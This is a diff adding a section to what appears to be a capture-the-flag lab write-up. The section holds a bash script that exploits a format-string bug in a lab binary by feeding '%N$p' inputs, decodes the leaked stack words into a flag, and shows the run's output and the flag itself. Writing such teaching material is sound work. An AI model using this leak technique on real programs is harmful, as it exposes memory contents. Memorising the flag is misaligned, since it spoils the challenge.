@@ -117,6 +117,44 @@ $ python3 solves/s04_format_string.py
 
 **Why it works:** the flag buffer occupies stack words 8–11, so `%8$p`…`%11$p` print it as little-endian 64-bit integers.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s04 -->
+_File: `challenges/pwn/scripts/lab/solves/s04_format_string.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 04 Format string from a Kali terminal: leak %N$p one position per run, decode each word as little-endian text.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+cd ../public/04
+out=""
+for i in $(seq 6 20); do
+  w=$(echo "%$i\$p" | ./chall | grep -o '0x[0-9a-f]*' | head -1 || true)
+  [ -z "$w" ] && continue
+  txt=$(printf '%016x' "$w" | fold -w2 | tac | tr -d '\n' | xxd -r -p | tr -d '\0\n')   # reverse the 8 bytes (little-endian)
+  if [[ -n "$txt" && "$txt" =~ ^[[:print:]]+$ && "$txt" != *%* ]]; then echo "    %$i\$p = $w -> $txt"; out+="$txt"; fi
+done
+echo "[*] joined: $out"
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' <<<"$out" | head -1)"
+```
+<!-- END demo-kali s04 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s04 -->
+```text
+$ bash solves/s04_format_string.sh
+%8$p = 0x7265707b47414c46 -> FLAG{per
+    %9$p = 0x725f705f746e6563 -> cent_p_r
+    %10$p = 0x6568745f73646165 -> eads_the
+    %11$p = 0xa7d6b636174735f -> _stack}
+[*] joined: FLAG{percent_p_reads_the_stack}
+[+] FLAG: FLAG{percent_p_reads_the_stack}
+```
+<!-- END demo-kali-output s04 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
